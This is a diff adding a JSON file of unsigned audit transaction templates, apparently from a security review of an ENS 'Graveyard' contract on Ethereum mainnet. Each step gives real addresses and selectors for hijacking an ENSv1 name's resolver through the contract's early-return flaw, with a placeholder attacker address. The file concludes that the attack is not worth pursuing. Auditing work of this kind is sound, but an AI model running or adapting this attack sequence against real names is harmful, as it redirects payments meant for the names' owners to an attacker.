@@ -1,0 +1,40 @@
+{
+  "chain_id": 1,
+  "network": "Ethereum mainnet",
+  "pinned_block": 26740779,
+  "note": "Unsigned audit templates only; no keys/signatures. Placeholder attacker 0x0000000000000000000000000000000000000399. Generate real calldata with broadcast/script/Ens.s.sol using your own ENSv1 label. VERDICT NO-GO (Graveyard holds 0 ETH/tokens; victim-dependent legacy ENSv1 payment; realizable extraction now $0).",
+  "transactions": [
+    {
+      "step": "setup-0-deploy-resolver",
+      "from": "<SENDER_ADDRESS>",
+      "to": null,
+      "value": "0",
+      "data_selector": null,
+      "decoded": "Deploy minimal AttackerResolver(attacker) returning attacker for addr(bytes32) (or set ATTACKER_RESOLVER env to an existing attacker resolver contract)."
+    },
+    {
+      "step": "setup-1-setResolver",
+      "from": "<SENDER_ADDRESS>",
+      "to": "0x00000000000C2E074eC69A0dFb2997BA6C7d2e1e",
+      "value": "0",
+      "data_selector": "0x1896f70a",
+      "decoded": "ENSRegistry.setResolver(namehash(<LABEL>.eth), attackerResolver) — only callable by current ENSv1 node owner/operator"
+    },
+    {
+      "step": "setup-2-setOwner",
+      "from": "<SENDER_ADDRESS>",
+      "to": "0x00000000000C2E074eC69A0dFb2997BA6C7d2e1e",
+      "value": "0",
+      "data_selector": "0x5b0fc9c3",
+      "decoded": "ENSRegistry.setOwner(namehash(<LABEL>.eth), Graveyard 0xDa021A2C1C2F99574D861Ef8c6fA745851BEB7F6)"
+    },
+    {
+      "step": "clear",
+      "from": "<ANY_SENDER>",
+      "to": "0xDa021A2C1C2F99574D861Ef8c6fA745851BEB7F6",
+      "value": "0",
+      "data_selector": "0xd62f4d37",
+      "decoded": "Graveyard.clear([DNS-encoded <LABEL>.eth]); deployed immutable Graveyard returns early on owner==address(this) without clearing ENSv1 resolver"
+    }
+  ]
+}
